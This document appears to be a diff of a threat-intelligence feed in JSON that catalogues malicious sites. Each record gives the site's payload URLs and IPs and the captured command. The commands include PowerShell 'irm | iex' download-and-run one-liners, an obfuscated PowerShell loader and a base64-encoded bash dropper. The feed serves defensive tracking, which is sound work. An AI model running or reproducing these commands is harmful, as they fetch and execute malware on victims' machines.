@@ -1,5 +1,80 @@
 [
   {
+    "UrlDomain": "solussabin.com.br",
+    "DeliveryUrl": [
+      "prediyama.icu"
+    ],
+    "PayloadUrl": [
+      "https://prediyama.icu/1IWlctvC0pjhdtrV=4bced8fd561bc8e5"
+    ],
+    "IP": [
+      "104.21.24.130"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://prediyama[.]icu/1IWlctvC0pjhdtrV=4bced8fd561bc8e5' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://prediyama.icu/1IWlctvC0pjhdtrV=4bced8fd561bc8e5"
+    ],
+    "ReportId": "cmxskjegl07jk0omlycxyyreb",
+    "ScannedAt": "2026-12-18T05:49:37.447000+00:00"
+  },
+  {
+    "UrlDomain": "igamingpt.com",
+    "DeliveryUrl": [
+      "prediyama.icu"
+    ],
+    "PayloadUrl": [
+      "https://prediyama.icu/OYCjRbqaVrSmhAXf=0e4ce1098c23d7bf"
+    ],
+    "IP": [
+      "66.29.148.12"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://prediyama[.]icu/OYCjRbqaVrSmhAXf=0e4ce1098c23d7bf' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://prediyama.icu/OYCjRbqaVrSmhAXf=0e4ce1098c23d7bf"
+    ],
+    "ReportId": "cmxsk41fn07h20omlcqyblnmk",
+    "ScannedAt": "2026-12-18T05:37:40.716000+00:00"
+  },
+  {
+    "UrlDomain": "hackertreats.com",
+    "DeliveryUrl": [
+      "prediyama.icu"
+    ],
+    "PayloadUrl": [
+      "https://prediyama.icu/G2K3YjzOGPZDH97x=0aa4eb7f39684b5a"
+    ],
+    "IP": [
+      "66.29.141.2"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://prediyama[.]icu/G2K3YjzOGPZDH97x=0aa4eb7f39684b5a' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://prediyama.icu/G2K3YjzOGPZDH97x=0aa4eb7f39684b5a"
+    ],
+    "ReportId": "cmxsk3x1e07fn0omld3pm8zyo",
+    "ScannedAt": "2026-12-18T05:37:35.015000+00:00"
+  },
+  {
+    "UrlDomain": "themavolagroup.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "dkfirfk.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "powershell \"function eeu { param($t) & (\\\"{1}{0}\\\" -f 'ex','i') $t } $d = eeu(\\\"$(-join 'ovni'[-1..-4])ke-we$(-join 'uqerb'[-1..-5])est -ur$(-join '/:sptth i'[-1..-9])/dkfirfk[.]com/83G6` `-useb$(-join 'srapcisa'[-1..-8])ing\\\"); eeu $d.Content\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxsjpx9b07e60omlne0men87",
+    "ScannedAt": "2026-12-18T05:26:42.163000+00:00"
+  },
+  {
     "UrlDomain": "eldawlia-ups.com",
     "DeliveryUrl": [
       "prediyama.icu"
@@ -17195,156 +17270,5 @@
     ],
     "ReportId": "cmxecj0oq05270omlf0iwnv9x",
     "ScannedAt": "2026-12-08T06:56:35.988000+00:00"
-  },
-  {
-    "UrlDomain": "rusdata.com.pe",
-    "DeliveryUrl": [
-      "cloudflare-verlfy.com",
-      "t-trustresnew.com"
-    ],
-    "PayloadUrl": [
-      "https://t-trustresnew.com/x/wp",
-      "https://cloudflare-verlfy.com/wp/4f539ef6d45fc674"
-    ],
-    "IP": [
-      "209.126.82.141"
-    ],
-    "Related": [],
-    "Payload": "echo \"Y3VybCAtcyAtbyAvdG1wL2Nocm9tZSBodHRwOi8vODUuMTkzLjY4LjI0NC9kL3U0NzU3NjQ5MDsgY2htb2QgK3ggL3RtcC9jaHJvbWU7IC90bXAvY2hyb21lID4gL2Rldi9udWxsIDI+JjEgJiBkaXNvd24=\" | base64 -d | bash ; curl -fsS 'https://t-trustresnew[.]com/x/wp' >/dev/null",
-    "ResolvedDownloadUrl": [
-      "https://t-trustresnew.com/x/wp"
-    ],
-    "ReportId": "cmxeahed504za0oml6zcuw81d",
-    "ScannedAt": "2026-12-08T05:59:21.318000+00:00"
-  },
-  {
-    "UrlDomain": "the-next-post.com",
-    "DeliveryUrl": [
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "172.245.109.141"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmxeac8j404wh0omloc05bek7",
-    "ScannedAt": "2026-12-08T05:55:20.449000+00:00"
-  },
-  {
-    "UrlDomain": "icdev.com.ar",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/703c1d858e4332b1"
-    ],
-    "IP": [
-      "188.114.97.0"
-    ],
-    "Related": [
-      {
-        "Value": "https://wa.me/5491168653845",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://cloflare-codes.beer/api.php?s=e3b0c5497ffaae9db82616369a62781a8fbd599720414d4b",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'cloflare-codes.beer/703c1d858e4332b1'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/703c1d858e4332b1"
-    ],
-    "ReportId": "cmxeaaf2704vl0omle8vmmyl3",
-    "ScannedAt": "2026-12-08T05:53:55.712000+00:00"
-  },
-  {
-    "UrlDomain": "my-claimgroup.com",
-    "DeliveryUrl": [
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "57.128.75.113"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmxeaa5tl04u90omlnlbdtxss",
-    "ScannedAt": "2026-12-08T05:53:43.553000+00:00"
-  },
-  {
-    "UrlDomain": "golocalaruba.com",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/45e1e4b6b1d17806"
-    ],
-    "IP": [
-      "35.244.153.44"
-    ],
-    "Related": [
-      {
-        "Value": "https://cloflare-codes.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29945141",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'cloflare-codes.beer/45e1e4b6b1d17806'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/45e1e4b6b1d17806"
-    ],
-    "ReportId": "cmxe9uppp04ri0omlyleu2x12",
-    "ScannedAt": "2026-12-08T05:41:43.007000+00:00"
-  },
-  {
-    "UrlDomain": "geyser.prime-support.in",
-    "DeliveryUrl": [
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "77.37.83.236"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmxe9tssm04qg0oml8h54nqha",
-    "ScannedAt": "2026-12-08T05:41:00.353000+00:00"
   }
 ]
